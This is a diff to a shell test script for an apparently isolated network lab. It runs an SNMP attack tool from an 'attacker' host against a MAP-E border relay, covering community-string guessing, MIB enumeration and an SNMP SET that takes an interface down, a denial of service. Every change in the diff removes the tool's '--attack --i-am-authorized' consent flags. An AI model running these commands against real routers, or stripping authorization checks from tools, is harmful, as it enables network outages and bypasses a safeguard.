@@ -74,7 +74,7 @@ else no "no conntrack binding generated on BR"; fi
 
 # ---------------------------------------------------------------- 1. snmp-recon
 echo "== snmp-recon =="
-on attacker $PT snmp snmp-recon -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-recon -i eth1 \
    --target "$BR_V6" --agent "$BR_V6" --agent-mac "$BR_MAC" \
    --communities "public,private,cable,cisco" --timeout 4 >/tmp/mape-recon.log 2>&1
 sed 's/^/    /' /tmp/mape-recon.log
@@ -92,7 +92,7 @@ from scapy.sendrecv import send
 send(IP(src='${INNER_SRC}', dst='${SERVER_V4}')/UDP(sport=${FLOW_SPORT}, dport=53)/DNS(rd=1, qd=DNSQR(qname='mape-mib.example.com')), verbose=0)
 " >/dev/null 2>&1
 sleep 0.5
-on attacker $PT snmp snmp-transition-enum -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-transition-enum -i eth1 \
    --target "$BR_V6" --agent "$BR_V6" --agent-mac "$BR_MAC" \
    --community public --mib all --max-rows 50 --timeout 4 >/tmp/mape-enum.log 2>&1
 sed 's/^/    /' /tmp/mape-enum.log
@@ -110,7 +110,7 @@ echo "$ENUM" | grep -q "1.3.6.1.2.1.234.1"   && ok "[attacker-observable] NATV2-
 # ---------------------------------------------------------------- 3. snmp-set-abuse
 echo "== snmp-set-abuse =="
 read_adminstatus(){
-  on attacker $PT snmp snmp-transition-enum -i eth1 --attack --i-am-authorized \
+  on attacker $PT snmp snmp-transition-enum -i eth1 \
      --target "$BR_V6" --agent "$BR_V6" --agent-mac "$BR_MAC" \
      --community public --base-oid "1.3.6.1.2.1.2.2.1.7" --max-rows 5 --timeout 4 2>/dev/null \
    | sed 's/\x1b\[[0-9;]*m//g' \
@@ -121,7 +121,7 @@ PRE_ADMIN=$(read_adminstatus)
 PRE_PING=$(on ce ping -c2 -W2 -I "$INNER_SRC" "$SERVER_V4" 2>&1 | grep -oE '[0-9]+ received' | grep -oE '^[0-9]+')
 echo "  [attacker-observable] pre-SET ifAdminStatus.2=${PRE_ADMIN:-?} ; [lab-instrumented] CE ping=${PRE_PING:-0}/2"
 
-on attacker $PT snmp snmp-set-abuse -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-set-abuse -i eth1 \
    --target "$BR_V6" --agent "$BR_V6" --agent-mac "$BR_MAC" \
    --community private --oid "1.3.6.1.2.1.2.2.1.7.2" --value 2 --vtype int --timeout 4 \
    >/tmp/mape-set-priv.log 2>&1
@@ -143,7 +143,7 @@ if ! echo "$POST_LINK" | grep -qE '<[^>]*\bUP\b[^>]*>' && [ "${PRE_PING:-0}" -ge
 else no "lab-instrumented DoS check failed (link=${POST_LINK} ping=${POST_PING:-0})"; fi
 
 restore_br_softwire; sleep 0.5
-on attacker $PT snmp snmp-set-abuse -i eth1 --attack --i-am-authorized \
+on attacker $PT snmp snmp-set-abuse -i eth1 \
    --target "$BR_V6" --agent "$BR_V6" --agent-mac "$BR_MAC" \
    --community public --oid "1.3.6.1.2.1.2.2.1.7.2" --value 2 --vtype int --timeout 4 \
    >/tmp/mape-set-pub.log 2>&1
